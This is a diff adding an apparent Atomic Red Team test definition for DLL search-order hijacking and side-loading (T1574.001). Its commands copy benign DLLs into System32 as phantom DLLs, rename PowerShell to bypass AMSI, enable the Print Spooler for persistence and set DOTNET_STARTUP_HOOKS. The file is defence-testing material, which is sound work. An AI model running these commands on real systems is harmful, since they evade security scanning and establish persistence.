@@ -1,0 +1,43 @@
+{
+  "ID": "T1574.001",
+  "Title": "Hijack Execution Flow: DLL",
+  "Description": "Adversaries hijack the order or location in which legitimate processes load DLLs, planting malicious or vulnerable DLLs in search paths, side-loading locations, or environment-variable-controlled paths so their code executes in the context of a trusted process.",
+  "atomic_tests": [
+    {
+      "title": "DLL Search Order Hijacking - amsi.dll",
+      "auto_generated_guid": "8549ad4b-b5df-4a2d-a3d7-2aee9e7052a3",
+      "description": "Copies powershell.exe and amsi.dll to a non-standard path and runs the renamed executable so it loads amsi.dll from that path, bypassing AMSI.",
+      "command": "copy %windir%\\System32\\windowspowershell\\v1.0\\powershell.exe %APPDATA%\\updater.exe\ncopy %windir%\\System32\\amsi.dll %APPDATA%\\amsi.dll\n%APPDATA%\\updater.exe -Command exit\n"
+    },
+    {
+      "title": "Phantom Dll Hijacking - WinAppXRT.dll",
+      "auto_generated_guid": "46ed938b-c617-429a-88dc-d49b5c9ffedb",
+      "description": "Copies amsi.dll, renames it to WinAppXRT.dll, places it in System32, and sets the APPX_PROCESS environment variable so it is loaded by .NET applications.",
+      "command": "copy %windir%\\System32\\amsi.dll %APPDATA%\\amsi.dll\nren %APPDATA%\\amsi.dll WinAppXRT.dll\ncopy %APPDATA%\\WinAppXRT.dll %windir%\\System32\\WinAppXRT.dll\nreg add \"HKEY_CURRENT_USER\\Environment\" /v APPX_PROCESS /t REG_EXPAND_SZ /d \"1\" /f\n"
+    },
+    {
+      "title": "Phantom Dll Hijacking - ualapi.dll",
+      "auto_generated_guid": "5898902d-c5ad-479a-8545-6f5ab3cfc87f",
+      "description": "Copies amsi.dll, renames it to ualapi.dll, places it in System32, and sets the Print Spooler service to auto-start so the phantom DLL loads on system restart.",
+      "command": "copy %windir%\\System32\\amsi.dll %APPDATA%\\amsi.dll\nren %APPDATA%\\amsi.dll ualapi.dll\ncopy %APPDATA%\\ualapi.dll %windir%\\System32\\ualapi.dll\nsc config Spooler start=auto\n"
+    },
+    {
+      "title": "DLL Side-Loading using the Notepad++ GUP.exe binary",
+      "auto_generated_guid": "65526037-7079-44a9-bda1-2cb624838040",
+      "description": "Executes the GUP.exe binary used by Notepad++ for updates, causing it to side-load a malicious libcurl DLL.",
+      "command": "\"#{gup_executable}\"\n"
+    },
+    {
+      "title": "DLL Side-Loading using the dotnet startup hook environment variable",
+      "auto_generated_guid": "d322cdd7-7d60-46e3-9111-648848da7c02",
+      "description": "Sets the DOTNET_STARTUP_HOOKS environment variable to a preloader DLL and runs dotnet so the DLL is loaded at startup of any .NET core application.",
+      "command": "set DOTNET_STARTUP_HOOKS=\"#{preloader_dll}\"\ndotnet -h > nul\necho.\n"
+    },
+    {
+      "title": "DLL Search Order Hijacking,DLL Sideloading Of KeyScramblerIE.DLL Via KeyScrambler.EXE",
+      "auto_generated_guid": "c095ad8e-4469-4d33-be9d-6f6d1fb21585",
+      "description": "Downloads and installs KeyScrambler, then copies its executable to a temp directory and runs it to demonstrate side-loading of a missing KeyScramblerIE.dll from the current working directory.",
+      "command": "Write-Host 1.Downloading KeyScrambler from official website to temp directory\nInvoke-WebRequest -Uri \"https://download.qfxsoftware.com/download/latest/KeyScrambler_Setup.exe\" -OutFile $env:Temp\\KeyScrambler_Setup.exe\nWrite-Host 2.Installing KeyScrambler with KeyScrambler_Setup.exe from temp directory\nStart-Process -FilePath $env:Temp\\KeyScrambler_Setup.exe -ArgumentList /S -Wait\nWrite-Host 3.Copying KeyScrambler.exe to temp folder,to avoid permission issues, which calls KeyScramblerIE.dll in CWD i.e. temp\nCopy-Item \"C:\\Program Files (x86)\\KeyScrambler\\KeyScrambler.exe\" -Destination $env:TEMP\\KeyScrambler.exe\nWrite-Host 4.Executing KeyScrambler.exe, you should see a popup of missing KeyScramblerIE.dll, you can close this popup\nStart-Process -FilePath $env:Temp\\KeyScrambler.exe\nWrite-Host 5.A modified KeyScramblerIE.dll can be copied to temp, which can be misused by Attacker"
+    }
+  ]
+}
